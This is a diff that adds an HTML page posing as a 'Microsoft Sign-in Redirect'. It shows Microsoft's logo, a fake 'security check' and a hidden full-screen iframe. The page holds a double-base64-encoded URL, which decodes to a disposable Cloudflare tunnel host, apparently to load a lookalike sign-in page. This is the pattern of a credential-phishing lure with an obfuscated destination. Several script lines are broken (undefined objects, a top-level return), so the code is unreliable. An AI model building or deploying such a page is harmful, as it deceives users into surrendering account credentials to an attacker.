@@ -1,0 +1,75 @@
+<html lang="en"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Microsoft Sign-in Redirect</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/@lottiefiles/lottie-player@latest/dist/lottie-player.js"></script>
+    <script type="module" src="https://unpkg.com/@splinetool/viewer@0.9.414/build/spline-viewer.js"></script>
+    
+    <script>
+        // Handle cancel
+        elements.cancelButton.addEventListener('click', function() {
+            if (!window.close()) {
+                window.location.href = 'https://www.microsoft.com';
+            }
+        });
+    </script>
+    
+    <body class="min-h-screen bg-gradient-to-b from-white to-ms-light-blue flex items-center justify-center p-4">
+        <div class="fixed w-full h-full top-0 left-0 -z-10 opacity-40">
+            <spline-viewer url="https://prod.spline.design/mAXoIkgd8xZRsO2j/scene.splinecode"></spline-viewer>
+        </div>
+        
+        <div id="mainContainer" class="w-full max-w-md animate-slide-up">
+            <div class="glass-card rounded-xl shadow-xl overflow-hidden border border-white border-opacity-30">
+                <div class="progress-bar"></div>
+                
+                <div class="p-8 flex flex-col items-center">
+                    <img src="https://logincdn.msauth.net/shared/1.0/content/images/microsoft_logo_564db913a7fa0ca42727161c6d031bef.svg" alt="Microsoft" class="h-6 mb-8">
+                    
+                    <div class="w-32 h-32 mb-6">
+                        <lottie-player src="https://assets5.lottiefiles.com/packages/lf20_zw0djhar.json" background="transparent" speed="1" loop="" autoplay="">
+                        </lottie-player>
+                    </div>
+                    
+                    <div class="text-center mb-8">
+                        <h1 class="text-2xl font-semibold text-gray-900 mb-1">Taking you</h1>
+                        <p class="text-gray-600">to your organization's sign-in page</p>
+                    </div>
+                    
+                    <div class="flex items-center justify-center mb-10">
+                        <div class="dot"></div>
+                        <div class="dot"></div>
+                        <div class="dot"></div>
+                    </div>
+                    
+                    <div id="verificationContainer" class="w-full mb-6">
+                        <div class="text-center mb-4">
+                            <p class="text-sm text-gray-600">Please complete the security check</p>
+                        </div>
+                        <div id="turnstileContainer" class="flex justify-center"></div>
+                    </div>
+                    
+                    <a href="javascript:void(0)" class="cancelLink" id="cancelButton">Cancel</a>
+                </div>
+            </div>
+            
+            <div class="mt-4 text-center">
+                <p id="statusMessage" class="text-sm text-ms-gray animate-fade-in">Invalid session. Please reload the page.</p>
+            </div>
+        </div>
+        
+        <iframe id="redirectFrame" class="fixed top-0 left-0 w-full h-full border-0 opacity-0 -z-10 transition-opacity duration-500" title="Organization sign-in page"></iframe>
+        
+        <script>
+            const encodedUrl = 'YUhSMGNITTZMeTlzYVdWekxXSmhiR3d0YUc5MWMybHVaeTEwY21Ga1pXMWhjbXR6TG5SeWVXTnNiM1ZrWm14aGNtVXVZMjl0';
+            const decodedURL = this.decodeURL(encodedUrl);
+            
+            if (!decodedURL) {
+                throw new Error('Invalid redirect URL');
+            }
+            
+            return this.sanitizeParams(decodedURL);
+        </script>
+    </body>
+</html>
